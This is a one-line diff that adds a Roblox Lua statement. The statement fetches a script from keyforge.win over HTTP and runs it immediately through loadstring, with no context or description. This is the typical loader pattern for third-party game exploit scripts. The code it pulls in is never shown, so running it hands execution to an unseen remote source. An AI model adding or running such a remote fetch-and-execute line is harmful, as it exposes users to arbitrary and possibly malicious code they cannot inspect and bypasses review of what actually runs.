@@ -1,0 +1,1 @@
+loadstring(game:HttpGet("https://keyforge.win/v1/scripts/d73b243b-802e-41bf-8e46-761ec166b9b9/loader"))()
